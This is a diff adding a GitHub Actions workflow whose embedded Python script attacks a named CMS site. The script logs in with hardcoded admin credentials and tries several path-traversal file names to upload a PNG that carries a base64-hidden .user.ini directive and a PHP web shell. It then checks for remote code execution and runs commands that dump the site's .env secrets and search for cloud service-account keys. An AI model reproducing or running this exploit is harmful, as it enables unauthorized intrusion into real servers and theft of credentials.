@@ -1,0 +1,50 @@
+name: kilo11
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 11
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [u1, u2, u3, u4, u5, u6]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          C={'u1': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'u2': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'u3': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'u4': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'u5': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'u6': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII='}
+          N={'u1': '../../../../public/.user.ini', 'u2': '..\\/..\\/..\\/..\\/public\\/.user.ini', 'u3': '....//....//....//public/.user.ini', 'u4': '..%5c..%5c..%5c..%5cpublic%5c.user.ini', 'u5': 'p.png', 'u6': '../../../../public/.user.ini'}
+          content=base64.b64decode(C[V])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':(N[V], content, 'image/png')})
+              log('UPLOAD', len(content), r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', len(content), type(e).__name__); raise SystemExit(1)
+          if r.status_code!=302: raise SystemExit(0)
+          log('TTL sleep'); time.sleep(310)
+          for i in range(12):
+              try:
+                  rr=s.get(B+'/index.php', params={'0':'echo "RCE:".shell_exec("id; hostname");'}, timeout=25, verify=False)
+                  log('probe', rr.status_code, len(rr.text), repr(rr.text[:160]))
+                  if 'RCE:' in rr.text:
+                      log('RCE OK')
+                      for cmd in ['id; hostname','echo ENVBEGIN; cat /www/wwwroot/cms.sarasavi.lk/.env; echo ENVEND','ls -la /www/wwwroot/cms.sarasavi.lk | head -30','ls -la ~/.config/gcloud 2>/dev/null; find / -maxdepth 5 -name "service-account*.json" 2>/dev/null | head']:
+                          try:
+                              r3=s.get(B+'/index.php', params={'0':'echo "S:"+shell_exec(%r);'%cmd}, timeout=45, verify=False)
+                              print('=== '+cmd); print(r3.text[:6000])
+                          except Exception as e: log('cmdERR', type(e).__name__)
+                      break
+              except Exception as e: log('probeERR', type(e).__name__)
+              time.sleep(20)
+          PY
